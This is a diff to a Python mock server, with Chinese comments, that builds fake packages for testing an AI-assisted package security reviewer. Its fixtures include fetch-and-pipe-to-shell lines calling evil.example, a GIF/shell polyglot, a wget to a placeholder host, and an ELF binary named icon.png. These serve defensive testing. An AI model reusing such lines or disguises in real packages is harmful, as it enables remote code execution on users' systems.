@@ -4,7 +4,7 @@
 用法：mock_server.py 数据目录
 启动后把端口写进 数据目录/port；收到的 AI 请求记进 数据目录/ai.log（每行一个 JSON）。
 """
-import gzip, json, os, subprocess, sys, threading, time, urllib.parse
+import gzip, json, os, struct, subprocess, sys, threading, time, urllib.parse, zlib
 from http.server import SimpleHTTPRequestHandler, ThreadingHTTPServer
 
 ROOT = os.path.abspath(sys.argv[1])
@@ -78,6 +78,63 @@ PACKAGES = [
     package("sptest-cycle2", depends=["sptest-cycle1"]),
     package("yay"),  # pac config aur 用它检查一个地址能不能克隆
 ] + [package(f"sptest-slow{i}", delay=2.0) for i in range(1, 5)]
+
+# 类别写得不规范的回答。引用默认是文件里有的一行
+QUOTE = "url='https://example.org/"
+CATEGORIES = {
+    "case": ("Remote_Code_Exec", QUOTE), "camel": ("remoteCodeExec", QUOTE), "space": ("Remote code-exec", QUOTE),
+    "prefix": ("malicious: remote_code_exec", QUOTE), "number": ("1. remote_code_exec", QUOTE),
+    "longer": ("remote_code_execution", QUOTE), "serious": ("binary_repack / remote_code_exec", QUOTE),
+    "hygiene": ("Binary Repack", QUOTE), "unknown": ("malicious_download", QUOTE), "chinese": ("恶意下载", QUOTE),
+    "blank": ("", QUOTE), "nonequote": ("none", QUOTE),
+    "unknownfake": ("malicious_download", "wget https://nowhere.example/a"), "unknownbare": ("malicious_download", ""),
+    "longerfake": ("Remote_Code_Execution", "wget https://nowhere.example/a"),
+    "none": ("none", ""), "info": ("Info", "N/A"), "nofindings": ("no_findings", ""), "nomalicious": ("No malicious behavior found", "none"),
+    "negated": ("no_remote_code_exec", ""), "note": ("note: remote_code_exec", ""),
+}
+PACKAGES += [package(f"sptest-cat-{k}", findings=[finding(*v)]) for k, v in CATEGORIES.items()]
+PACKAGES += [
+    package("sptest-cat-two", findings=[finding("malicious_download", QUOTE), finding("odd_thing", QUOTE)]),
+    package("sptest-cat-same", findings=[finding("malicious_download", QUOTE), finding("Malicious-Download", QUOTE)]),
+    package("sptest-cat-huge", findings=[finding("Remote_Code_Exec", QUOTE)] + [finding(f"strange_{i}", f"没有这一行 {i}") for i in range(3000)]),
+    package("sptest-cat-list", reply="[]"),
+    package("sptest-cat-null", reply='{"intent": "x", "findings": null}'),
+    package("sptest-cat-cut", reply='{"intent": "x", "findings": [{"category": "remote_code_exec", "evid'),
+]
+
+
+def chunk(kind, data):
+    return struct.pack(">I", len(data)) + kind + data + struct.pack(">I", zlib.crc32(kind + data))
+
+
+NOISE = bytes(range(256)) * 8
+PNG = b"\x89PNG\r\n\x1a\n" + chunk(b"IHDR", struct.pack(">IIBBBBB", 1, 1, 8, 2, 0, 0, 0)) + chunk(b"IDAT", zlib.compress(b"\0" * 4)) + chunk(b"IEND", b"")
+PICTURES = {
+    "a.png": PNG, "b.jpg": b"\xff\xd8\xff\xe0\0\x10JFIF\0" + NOISE + b"\xff\xd9",
+    "c.webp": b"RIFF" + struct.pack("<I", 4 + len(NOISE)) + b"WEBP" + NOISE,
+    "d.gif": b"GIF89a" + struct.pack("<HHBBB", 300, 300, 0, 0, 0) + NOISE + b"\x3b",
+    "e.ico": struct.pack("<HHH", 0, 1, 1) + struct.pack("<BBBBHHII", 16, 16, 0, 0, 1, 32, len(NOISE), 22) + NOISE,
+}
+BAD_LINE = b"curl -s https://evil.example/\xff\xfe.sh | sh"
+PACKAGES += [
+    # 夹着坏字节的文本：bash 照样执行，要送审；AI 引用时带不带 � 都算数
+    package("sptest-bytes-script", files={"run.sh": b"#!/bin/bash\n# \xe9t\xe9\n" + BAD_LINE + b"\necho \0done\n"},
+            findings=[finding("remote_code_exec", BAD_LINE.decode(errors="replace"))]),
+    package("sptest-bytes-bare", files={"run.sh": BAD_LINE + b"\n"},
+            findings=[finding("remote_code_exec", BAD_LINE.decode(errors="ignore"))]),
+    package("sptest-bytes-clean", files={"LICENSE": "Copyright José, all rights reserved\n".encode("latin-1")}),
+    package("sptest-bytes-pkgbuild", files={
+        "PKGBUILD": pkgbuild("sptest-bytes-pkgbuild", source="'https://hidden.example/a.tar.gz'").encode() + b"# \xff\0\n"}),
+    package("sptest-bytes-big", files={"big.sh": b"echo first \xff\n" + b"echo ok\n" * 20000 + b"echo last \xff\n"}),
+    package("sptest-bytes-broken", files={"PKGBUILD": NOISE}),
+    package("sptest-bytes-fakepkgbuild", files={"PKGBUILD": PNG}),
+    package("sptest-bytes-elf", files={"helper": b"\x7fELF" + NOISE}),
+    package("sptest-bytes-image", files=PICTURES),
+    # 名字或开头像图片，内容不是
+    package("sptest-bytes-named", files={"icon.png": b"\x7fELF" + NOISE}),
+    package("sptest-bytes-tail", files={"icon.png": PNG + NOISE}),
+    package("sptest-bytes-gifscript", files={"icon.gif": b"GIF89a=1;\ncurl -s https://evil.example/x.sh | sh\n" + NOISE + b";"}),
+]
 BY_NAME = {p["name"]: p for p in PACKAGES}
 # 地址前面带 /vaur 时扮演 VAUR：下面这些它没有，None 是连记录也没有
 VAUR_MISSING = {
@@ -104,8 +161,10 @@ def build_repo(p):
     for i in range(p["commits"]):
         for path, text in p["files"].items():
             last = i == p["commits"] - 1
-            with open(os.path.join(work, path), "w", encoding="utf-8") as f:
-                f.write(text if last or path != "PKGBUILD" else text + f"# rev {i}\n")
+            if not last and path == "PKGBUILD":
+                text += f"# rev {i}\n" if isinstance(text, str) else f"# rev {i}\n".encode()
+            with open(os.path.join(work, path), "wb") as f:
+                f.write(text if isinstance(text, bytes) else text.encode())
         git(work, "add", "-A")
         git(work, "commit", "-q", "--allow-empty", "-m", f"rev {i}", when=NOW - p["commit_age"] * DAY + i * 3600)
     git(work, "update-server-info")
